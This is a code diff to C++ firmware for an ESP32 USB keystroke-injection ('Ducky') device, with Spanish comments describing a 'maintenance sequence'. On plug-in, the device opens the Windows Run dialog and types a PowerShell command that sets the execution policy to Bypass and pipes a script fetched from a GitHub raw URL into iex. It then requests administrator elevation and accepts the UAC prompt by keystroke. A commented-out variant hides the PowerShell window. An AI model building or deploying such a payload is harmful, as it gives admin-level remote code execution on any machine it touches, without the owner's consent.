@@ -19,8 +19,6 @@ namespace Ducky {
 
     USBHIDKeyboard Keyboard;
 
-    const unsigned long USB_START_DELAY = 3000;
-
     // =====================================================
     // FUNCIONES GENÉRICAS DE TECLADO
     // =====================================================
@@ -101,7 +99,7 @@ namespace Ducky {
     }
 
     // Presiona la tecla Windows junto con la tecla indicada.
-    inline void keyboardWin(uint8_t key) {
+    inline void keyboardGui(uint8_t key) {
         keyboardShortcut(KEY_LEFT_GUI, key);
     }
 
@@ -173,33 +171,23 @@ namespace Ducky {
     // Ejecuta la secuencia de mantenimiento configurada.
     inline void execute() {
         StatusLed::setBlue();
-        delay(USB_START_DELAY);
+        delay(1000);
         StatusLed::setCyan();
 
         // Abrir Ejecutar (Windows + r)
-        keyboardWin('r');
-        delay(750);
+        keyboardGui('r');
+        delay(400);
 
         // Escribir CMD
-        keyboardText("powershell");
+        keyboardText("powershell Set-ExecutionPolicy Bypass -Scope Process -Force; irm 'https://raw.githubusercontent.com/jesusbmx/ESP32_Ducky/refs/heads/master/Ps.ps1' | iex; exit");
 
         // Solicitar CMD como administrador (Ctrl + Shift + Enter)
         keyboardShortcut(KEY_LEFT_CTRL, KEY_LEFT_SHIFT, KEY_RETURN);
-        delay(1000);
+        delay(2000);
 
         keyboardArrowLeft();
         keyboardKey(KEY_RETURN);
-        delay(3000);
-
-        keyboardType(
-            "Set-ExecutionPolicy Bypass -Scope Process -Force; irm 'https://raw.githubusercontent.com/jesusbmx/ESP32_Ducky/refs/heads/master/Ps.ps1' | iex; exit"
-        );
-        /*keyboardType("start \"\" powershell -WindowStyle Hidden -NoProfile -Command \"");
-        keyboardType("Set-ExecutionPolicy Bypass -Scope Process -Force; irm 'https://raw.githubusercontent.com/jesusbmx/ESP32_Ducky/refs/heads/master/Ps.ps1' | iex");
-        keyboardType("\" ");
-        //keyboardType("\" && exit");*/
-        keyboardKey(KEY_RETURN);
-        delay(500);
+        delay(2000);
 
         StatusLed::setGreen();
     }
